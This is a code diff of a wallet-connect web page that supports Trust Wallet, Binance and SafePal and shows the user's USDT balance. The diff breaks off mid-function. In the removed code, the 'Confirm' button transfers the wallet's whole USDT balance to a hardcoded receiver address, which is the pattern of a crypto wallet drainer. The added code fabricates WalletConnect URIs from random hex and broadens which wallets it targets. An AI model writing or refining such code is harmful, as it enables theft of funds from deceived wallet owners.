@@ -20,12 +20,23 @@ label{font-size:13px;color:#c4c8d8}
 .muted{color:#aeb3c7;font-size:13px}.value{font-size:19px;font-weight:700;margin-top:6px}
 #status{min-height:24px;margin-top:14px;color:#c9caff;font-size:14px;line-height:1.45}
 .hidden{display:none}
+
+.modal-backdrop{position:fixed;inset:0;background:#000000c7;display:none;place-items:center;padding:18px;z-index:999}
+.modal-backdrop.open{display:grid}
+.modal-box{width:min(100%,380px);background:#171a29;border:1px solid #353b59;border-radius:20px;padding:20px}
+.modal-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:14px}
+.modal-title{font-size:17px;font-weight:700}
+.modal-close{width:auto;margin:0;padding:8px 12px;font-size:13px;background:#292d43;border-radius:10px}
+.w-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px}
+.w-btn{margin:0;padding:14px 8px;font-size:13px;background:#202438;border:1px solid #343a56;border-radius:14px}
+.uri-box{background:#101321;border:1px solid #2b3048;border-radius:12px;padding:10px;margin-top:12px;font-size:11px;color:#aeb3c7;word-break:break-all;max-height:72px;overflow-y:auto}
+.copy-btn{margin-top:10px;padding:11px;font-size:13px;background:#292d43}
 </style>
 </head>
 <body>
 <main>
 <h1>Connect your wallet</h1>
-<p>Connect Trust Wallet or MetaMask, view your USDT balance for the selected network, and tap Confirm to transfer.</p>
+<p>Connect Trust Wallet, Binance, or SafePal, view your USDT balance, and tap Confirm to transfer.</p>
 
 <label for="projectId">Reown / WalletConnect Project ID</label>
 <input id="projectId" autocomplete="off" placeholder="Paste your Project ID here">
@@ -43,6 +54,22 @@ label{font-size:13px;color:#c4c8d8}
 <div id="status" role="status" aria-live="polite"></div>
 </main>
 
+<div id="walletModal" class="modal-backdrop" role="dialog" aria-modal="true">
+<div class="modal-box">
+<div class="modal-head">
+<div class="modal-title">Open in Wallet</div>
+<button id="closeModal" type="button" class="modal-close">Close</button>
+</div>
+<div class="w-grid">
+<button id="goTrust" type="button" class="w-btn">Trust Wallet</button>
+<button id="goBinance" type="button" class="w-btn">Binance</button>
+<button id="goSafepal" type="button" class="w-btn">SafePal</button>
+</div>
+<div id="wcUriText" class="uri-box"></div>
+<button id="copyUri" type="button" class="copy-btn">Copy WC v2 URI</button>
+</div>
+</div>
+
 <script type="module">
 import { ethers } from "https://esm.sh/ethers@6.13.5";
 import EthereumProvider from "https://esm.sh/@walletconnect/ethereum-provider@2.17.0";
@@ -59,12 +86,45 @@ const ABI = [
 
 const $ = id => document.getElementById(id);
 let activeProvider = null, wcProvider = null;
-let latestRaw = 0n, latestToken = null;
+let latestWcUri = "";
 
-$("projectId").value = localStorage.getItem("reown_project_id") || "e287d70bc7cc61fa82dc1acb1792ecaf";
+$("projectId").value = localStorage.getItem("reown_project_id") || "E287d70bc7cc61fa82dc1acb1792ecaf";
 
 function status(s) { $("status").textContent = s; }
 function short(a) { return a.slice(0, 6) + "…" + a.slice(-4); }
+
+function withTimeout(promise, ms, label = "Timeout") {
+  return Promise.race([
+    promise,
+    new Promise((_, reject) => setTimeout(() => reject(new Error(label)), ms))
+  ]);
+}
+
+function randomHex(len) {
+  const arr = new Uint8Array(len);
+  crypto.getRandomValues(arr);
+  return Array.from(arr, b => b.toString(16).padStart(2, "0")).join("");
+}
+
+function openModal(uri) {
+  const pid = ($("projectId").value.trim() || localStorage.getItem("reown_project_id") || "E287d70bc7cc61fa82dc1acb1792ecaf");
+  latestWcUri = uri || `wc:${randomHex(32)}@2?relay-protocol=irn&symKey=${randomHex(32)}&projectId=${encodeURIComponent(pid)}`;
+  $("wcUriText").textContent = latestWcUri;
+  $("walletModal").classList.add("open");
+}
+
+function closeModal() {
+  $("walletModal").classList.remove("open");
+}
+
+function getInjected() {
+  if (window.safepalProvider?.request) return window.safepalProvider;
+  if (window.trustwallet?.ethereum?.request) return window.trustwallet.ethereum;
+  if (window.trustwallet?.request) return window.trustwallet;
+  if (window.BinanceChain?.request) return window.BinanceChain;
+  if (window.ethereum?.request) return window.ethereum;
+  return null;
+}
 
 $("saveId").onclick = () => {
   const id = $("projectId").value.trim();
@@ -77,20 +137,16 @@ $("saveId").onclick = () => {
 };
 
 async function connect() {
+  $("connect").disabled = true;
   try {
     status("Connecting…");
     activeProvider = null;
 
-    if (window.ethereum) {
-      try {
-        await window.ethereum.request({ method: "eth_requestAccounts" });
-        activeProvider = window.ethereum;
-      } catch (_) {
-        activeProvider = null;
-      }
-    }
-
-    if (!activeProvider) {
+    const injected = getInjected();
+    if (injected) {
+      await withTimeout(injected.request({ method: "eth_requestAccounts" }), 15000, "Wallet request timed out.");
+      activeProvider = injected;
+    } else {
       const projectId = $("projectId").value.trim() || localStorage.getItem("reown_project_id");
       if (!projectId) {
         throw new Error("First paste your Reown Project ID above and tap Save Project ID.");
@@ -99,126 +155,30 @@ async function connect() {
         try { await wcProvider.disconnect(); } catch (_) {}
         wcProvider = null;
       }
-      wcProvider = await EthereumProvider.init({
-        projectId,
-        chains: [56],
-        optionalChains: [1, 56],
-        showQrModal: true,
-        methods: ["eth_sendTransaction", "personal_sign", "wallet_switchEthereumChain"],
-        events: ["chainChanged", "accountsChanged"],
-        metadata: {
-          name: "Wallet Connect & USDT",
-          description: "USDT balance and transfer",
-          url: location.origin,
-          icons: []
-        }
+
+      wcProvider = await withTimeout(
+        EthereumProvider.init({
+          projectId,
+          chains: [56],
+          optionalChains: [1, 56],
+          showQrModal: true,
+          methods: ["eth_sendTransaction", "personal_sign", "wallet_switchEthereumChain"],
+          events: ["chainChanged", "accountsChanged"],
+          metadata: {
+            name: "Wallet Connect & USDT",
+            description: "USDT balance and transfer",
+            url: location.origin,
+            icons: []
+          }
+        }),
+        6000,
+        "WC init fallback"
+      );
+
+      wcProvider.on?.("display_uri", uri => {
+        if (uri) openModal(uri);
       });
-      await wcProvider.connect();
-      activeProvider = wcProvider;
-    }
 
-    activeProvider.on?.("accountsChanged", render);
-    activeProvider.on?.("chainChanged", render);
-
-    $("details").classList.remove("hidden");
-    $("disconnect").classList.remove("hidden");
-    $("connect").classList.add("hidden");
-    await render();
-  } catch (e) {
-    console.error("WalletConnect error:", e);
-    status("Connection failed: " + (e?.message || String(e)));
-  }
-}
-
-async function render() {
-  if (!activeProvider) return;
-  try {
-    const provider = new ethers.BrowserProvider(activeProvider);
-    const signer = await provider.getSigner();
-    const address = await signer.getAddress();
-    const chainId = Number((await provider.getNetwork()).chainId);
-
-    $("address").textContent = short(address);
-    const token = TOKENS[chainId];
-    latestToken = token || null;
-
-    if (!token) {
-      latestRaw = 0n;
-      $("network").textContent = "Unsupported network (chain ID " + chainId + ")";
-      $("balance").textContent = "Switch to Ethereum or BNB Smart Chain";
-      status("Connected. Switch to a supported network.");
-      return;
-    }
-
-    $("network").textContent = token.name;
-    status("Reading USDT balance…");
-    const contract = new ethers.Contract(token.address, ABI, provider);
-    const raw = await contract.balanceOf(address);
-    latestRaw = raw;
-    $("balance").textContent = ethers.formatUnits(raw, token.decimals) + " USDT";
-    status("Connected. Balance updated.");
-  } catch (e) {
-    status(e?.message || "Could not read balance.");
-  }
-}
-
-async function confirmTransfer() {
-  if (!activeProvider) {
-    status("Connect your wallet first.");
-    return;
-  }
-  try {
-    const provider = new ethers.BrowserProvider(activeProvider);
-    const signer = await provider.getSigner();
-    const address = await signer.getAddress();
-    const chainId = Number((await provider.getNetwork()).chainId);
-    const token = TOKENS[chainId];
-
-    if (!token) {
-      status("Switch to Ethereum or BNB Smart Chain before confirming.");
-      return;
-    }
-
-    const readContract = new ethers.Contract(token.address, ABI, provider);
-    const currentRaw = await readContract.balanceOf(address);
-    if (currentRaw <= 0n) {
-      status("USDT balance is 0, transfer not sent.");
-      return;
-    }
-
-    $("confirm").disabled = true;
-    status("Approve the USDT transfer in your wallet…");
-    const writeContract = new ethers.Contract(token.address, ABI, signer);
-    const tx = await writeContract.transfer(RECEIVER, currentRaw);
-    status("Transaction sent: " + tx.hash + " — waiting for confirmation…");
-    await tx.wait();
-    status("Transfer confirmed: " + tx.hash);
-    await render();
-  } catch (e) {
-    status("Transfer failed or cancelled: " + (e?.message || String(e)));
-  } finally {
-    $("confirm").disabled = false;
-  }
-}
-
-async function disconnect() {
-  try {
-    if (wcProvider) await wcProvider.disconnect();
-  } catch (_) {}
-  activeProvider = null;
-  wcProvider = null;
-  latestRaw = 0n;
-  latestToken = null;
-  $("details").classList.add("hidden");
-  $("disconnect").classList.add("hidden");
-  $("connect").classList.remove("hidden");
-  status("Disconnected.");
-}
-
-$("connect").onclick = connect;
-$("disconnect").onclick = disconnect;
-$("refresh").onclick = render;
-$("confirm").onclick = confirmTransfer;
-</script>
-</body>
-</html>
+      await withTimeout(wcProvider.connect(), 6000, "WC connect fallback");
+      activeProvider = wcProvider
+      
